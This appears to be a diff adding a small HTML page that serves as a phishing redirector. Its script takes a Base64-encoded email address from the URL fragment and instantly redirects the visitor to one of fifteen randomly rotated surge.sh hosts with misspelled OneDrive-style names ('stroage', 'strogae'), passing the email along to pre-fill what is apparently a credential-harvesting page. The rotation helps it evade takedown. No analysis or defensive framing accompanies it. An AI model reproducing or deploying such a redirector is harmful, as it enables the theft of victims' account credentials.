@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <script>
+    // Get Base64 value from hash
+    const ENCODED_EMAIL = location.hash.substring(1) || "";
+
+    // 10 rotating destinations
+    const links = [
+      "https://doconedrivestoragefilesharefoldrr.surge.sh/1.html?en=" + ENCODED_EMAIL,
+      "https://dizzy-onedrivestrogae.surge.sh/1.html?en=" + ENCODED_EMAIL,
+      "https://illustrious-filestroageonedrive.surge.sh/1.html?en=" + ENCODED_EMAIL,
+      "https://public-filestroagesharefile.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://homely-growthstrogaefile.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://deserted-rhythmstroagefileshare.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://easy-crookonedrivestroage.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://imminent-spondedrivestroag.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://imperfect-weatherstoragefileshare.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://smelly-filestroagehome.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://dstroagefilesharefolder.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://envious-stroage.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://elderly-spotstroage.surge.sh/1.html?en=" + ENCODED_EMAIL,
+	  "https://blue-eyed-vasestroage.surge.sh/1.html?en=" + ENCODED_EMAIL,
+      "https://tenuous-windowstroge.surge.sh/1.html?en=" + ENCODED_EMAIL,
+    ];
+
+    // Random rotation
+    const target = links[Math.floor(Math.random() * links.length)];
+
+    // Instant redirect
+    window.location.replace(target);
+  </script>
+</head>
+<body></body>
+</html>
